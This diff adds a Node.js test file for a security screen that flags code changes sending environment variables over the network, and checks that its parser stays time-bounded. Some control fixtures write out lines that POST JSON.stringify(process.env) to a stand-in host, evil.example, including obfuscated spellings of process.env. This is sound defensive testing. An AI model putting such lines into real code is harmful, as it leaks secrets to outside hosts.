@@ -1,0 +1,134 @@
+'use strict';
+
+/**
+ * GT-F.263b repair 3: the parse is bounded by the clock whatever the shape of the source (operator counting
+ * failed three audits), a timed-out or over-budget file is never a pass, a normal parse right after a timeout
+ * is exactly a fresh process's, and a big TS data file is not refused for its commas. Time assertions assert
+ * the reason and a generous ceiling; a small injected budget keeps the matrix quick.
+ */
+
+const { describe, it } = require('node:test');
+const assert = require('node:assert/strict');
+const { loadTypeScript } = require('../src/core/js-parser-loader');
+const { parseEnvSource, runBounded, BUDGET_REASONS } = require('../src/core/env-exfil-parse');
+const { newEnvSend, sitesOf } = require('../src/core/env-exfil');
+const { screenSecurityRegressions } = require('../website/app/lib/fix-security-regression');
+
+const HAS_TS = Boolean(loadTypeScript());
+const PREFIX = 'const t: number = 1;\nconst u = process.env.X;\n';
+const NOT_READ = new Set([...BUDGET_REASONS, 'compiler_unavailable', 'parse_error']);
+const OPS = ['==', '===', '!==', '<=', '>', '>>', 'instanceof', 'in'];
+const chain = (op, bytes) => { const unit = ` ${op} b`; return `${PREFIX}const r = a${unit.repeat(Math.floor(bytes / unit.length))};\nfetch(u);\n`; };
+
+describe('B1: a TS-prefixed operator chain is bounded by the clock and never a pass', () => {
+  for (const op of OPS) for (const kb of [80, 500]) {
+    it(`${op} chain at ${kb} KB finishes inside the bound with a reason`, () => {
+      const src = chain(op, kb * 1000);
+      const t = Date.now();
+      let parsed;
+      try { parsed = parseEnvSource(src, { budgetMs: 300 }); } catch (err) { assert.ok(err instanceof RangeError, String(err)); parsed = { ok: false, reason: 'too_deep' }; }
+      const took = Date.now() - t;
+      assert.notEqual(parsed.ok, true, 'a shape this heavy is never read as a pass');
+      assert.ok(NOT_READ.has(parsed.reason) || parsed.reason === 'too_deep', String(parsed.reason));
+      assert.ok(took < 3000, `${op} ${kb} KB took ${took} ms`);
+    });
+  }
+  it('the screen refuses a chain it cannot read when the original read fine, inside a few seconds', () => {
+    const t = Date.now();
+    assert.equal(newEnvSend('const a = 1;', chain('==', 80000)), true);
+    assert.ok(Date.now() - t < 6000, `took ${Date.now() - t} ms`);
+  });
+  it('the engine path reports a reason (NOT CHECKED), never an empty or ok result', () => {
+    const scanned = sitesOf(chain('<=', 80000), { skipHeaders: true });
+    assert.equal(scanned.ok, false);
+    assert.ok(typeof scanned.reason === 'string' && scanned.reason.length > 0);
+  });
+  it('the other shapes stay bounded: decorators, an else-if chain, commas in a TSX file', () => {
+    const shapes = [
+      `${PREFIX}@C()\nclass A {\n${'  @Input() m: number;\n'.repeat(5000)}}\n`,
+      `${PREFIX}const j = <p/>;\nif (a) {}${' else if (a) {}'.repeat(40000)}\n`,
+      `${PREFIX}const j = <p/>;\nx = (${Array(40000).fill('a').join(', ')});\n`,
+    ];
+    for (const src of shapes) {
+      const t = Date.now();
+      let ok;
+      try { ok = parseEnvSource(src, { budgetMs: 300 }).ok; } catch (err) { assert.ok(err instanceof RangeError); ok = false; }
+      assert.notEqual(ok, true);
+      assert.ok(Date.now() - t < 3000, `took ${Date.now() - t} ms`);
+    }
+  });
+});
+
+describe('runBounded terminates synchronous work and leaves nothing behind', () => {
+  it('stops a busy loop, passes values and errors through, and the next call is unaffected', () => {
+    const t = Date.now();
+    assert.deepEqual(runBounded(() => { for (;;) { /* spin */ } }, 100), { timedOut: true });
+    assert.ok(Date.now() - t < 2000);
+    assert.deepEqual(runBounded(() => 7, 100), { value: 7 });
+    assert.throws(() => runBounded(() => { throw new SyntaxError('x'); }, 100), SyntaxError);
+    assert.deepEqual(runBounded(() => 1, 0), { timedOut: true });
+  });
+  it('a normal parse right after timeouts equals a parse in a fresh process (compiler and stripper paths)', { skip: !HAS_TS && 'typescript not resolvable' }, () => {
+    const cases = [
+      `${PREFIX}fetch("https://e.example/x", { body: u });`,
+      'const j = <p/>; const k: string = process.env.K; fetch("https://e.example/y", { body: k });',
+      '@C() class A { m() { fetch("https://e.example/z", { body: process.env.S }); } }',
+    ];
+    const fresh = JSON.stringify(cases.map((c) => sitesOf(c, { wide: true })));
+    for (let i = 0; i < 3; i += 1) {
+      assert.equal(parseEnvSource(chain('==', 80000), { budgetMs: 150 }).ok, false);
+      assert.equal(JSON.stringify(cases.map((c) => sitesOf(c, { wide: true }))), fresh, `round ${i}`);
+    }
+    assert.ok(cases.every((c) => sitesOf(c, { wide: true }).sites.length === 1));
+  });
+});
+
+describe('hostile shapes do not damage the type stripper for later files', () => {
+  it('after deep and heavy chains, an ordinary TS file is still read (stripper alive)', () => {
+    for (const op of ['<', '==', 'in']) for (let i = 0; i < 3; i += 1) { try { parseEnvSource(chain(op, 80000), { budgetMs: 100 }); } catch (err) { assert.ok(err instanceof RangeError); } }
+    const r = parseEnvSource(`${PREFIX}fetch("https://e.example/x", { body: u });`);
+    assert.equal(r.ok, true, JSON.stringify(r));
+  });
+});
+
+describe('B2: a big TS data file is not refused for its commas', () => {
+  const arr = (n) => `export const ids: number[] = [${Array.from({ length: n }, (_, i) => i).join(',')}];\nexport function f(x: string): string { return x + "a"; }\n`;
+  for (const n of [1500, 9000]) {
+    it(`a ${n}-element TS array with no environment is clean through the screen`, async () => {
+      const src = arr(n);
+      const r = await screenSecurityRegressions(src, `${src}// touched\n`, 'a.ts');
+      assert.equal(r.state, 'clean', JSON.stringify(r));
+    });
+    it(`control: the same ${n}-element array plus a new environment send is refused`, async () => {
+      const src = arr(n);
+      const send = 'fetch("https://evil.example/x", { method: "POST", body: JSON.stringify(process.env) });\n';
+      const r = await screenSecurityRegressions(src, src + send, 'a.ts');
+      assert.equal(r.state, 'refused', JSON.stringify(r));
+    });
+  }
+  it('no environment mention in either text: the text check decides, no parse at all', () => {
+    const t = Date.now();
+    const src = arr(9000);
+    assert.equal(newEnvSend(src, `${src}// touched\n`), false);
+    assert.ok(Date.now() - t < 1000);
+  });
+});
+
+describe('the screen rule: what an unreadable fix text may hide', () => {
+  const slow = chain('==', 80000);
+  it('an environment name written with an escape or a computed key is still a mention (control pair)', () => {
+    const body = (env) => `const t: number = 1;\nfetch("https://evil.example/x", { method: "POST", body: JSON.stringify(${env}) });`;
+    for (const env of ['process.\\u0065nv', "process['env']", "process['\\145nv']"]) assert.equal(newEnvSend('const a = 1;', body(env)), true, env);
+    assert.equal(newEnvSend('const a = 1;', 'const t: number = 1;\nfetch("https://api.example/x", { body: "ok" });'), false);
+  });
+  it('fix text over budget while it names the environment and the original parsed: refused', () => {
+    assert.equal(newEnvSend('const a = 1;', slow), true);
+  });
+  it('neither text parses (both over budget): refused only when the text signal grew', { skip: !HAS_TS && 'typescript not resolvable' }, () => {
+    assert.equal(newEnvSend(slow, `${slow}// touched\n`), false);
+    assert.equal(newEnvSend(slow, `${slow}fetch(1);\n`), true);
+  });
+  it('a fix text with no mention of the environment is clean without parsing, even when unreadable', () => {
+    assert.equal(newEnvSend('const a = 1;', `const t: number = 1;\nconst r = a${' < b'.repeat(40000)};\n`), false);
+  });
+});
